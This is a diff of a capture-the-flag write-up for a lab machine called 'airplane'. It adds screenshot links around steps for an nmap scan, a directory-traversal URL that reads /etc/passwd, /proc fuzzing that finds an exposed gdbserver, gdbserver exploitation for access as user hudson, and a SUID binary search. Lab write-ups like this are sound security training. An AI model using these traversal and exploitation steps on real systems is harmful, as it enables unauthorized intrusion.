@@ -27,7 +27,7 @@ nmap -sC -sV 10.10.244.135
 * **Port 8000/tcp:** Open — `Werkzeug/3.0.2 Python/3.8.10` HTTP server
 
 > **Key Observation:** The web application running on port 8000 automatically redirects to `http://airplane.thm:8000/?page=index.html`.
-
+![SCAN](screenshots/1.png)
 ---
 
 ## 2. Web Enumeration & Local File Inclusion (LFI)
@@ -41,9 +41,9 @@ By modifying the `page` parameter to perform directory traversal:
 ```text
 http://airplane.thm:8000/?page=../../../../../etc/passwd
 ```
-We can read arbitrary system files on the host system.
-
+We can read arbitrary system files on the host system
 ---
+![SCAN](screenshots/1.2.png)
 
 ## 3. Process Fuzzing via `/proc` & Discovering `gdbserver`
 
@@ -62,14 +62,14 @@ $i : $out"
   fi
 done
 ```
-
+![SCAN](screenshots/python_script.png)
 ### Script Output Analysis
 The script revealed an interesting process running at **PID 533**:
 
 ```text
 533 : /usr/bin/gdbserver 0.0.0.0:6048 airplane
 ```
-
+![SCAN](screenshots/PID_gdb.png)
 * **Target Service:** `gdbserver`
 * **Bound Port:** `6048`
 * **Executable Context:** `airplane`
@@ -101,7 +101,7 @@ With `gdbserver` listening on port `6048`, we can exploit it using `gdb` or Meta
 We have achieved Initial Access as the user **`hudson`**!
 
 ---
-
+![SCAN](screenshots/connection_get.png)
 ## 5. Lateral Movement (Hudson -> Carlos)
 
 After landing as `hudson`, we check file permissions and home directories:
@@ -118,13 +118,14 @@ drwxr-xr-x 16 hudson hudson 4.0K Apr 17  2024 hudson
 ```
 
 Attempting to access `/home/carlos` directly fails with `Permission denied`.
-
+![SCAN](screenshots/permission_denied.png)
 ### Searching for SUID Binaries
 We search for files with the SUID bit set (`-perm -4000` or `-perm -u=s`):
 
 ```bash
 find / -perm -u=s 2>/dev/null
 ```
+![SCAN](screenshots/.png)
 
 Interesting SUID binary binary found:
 ```text
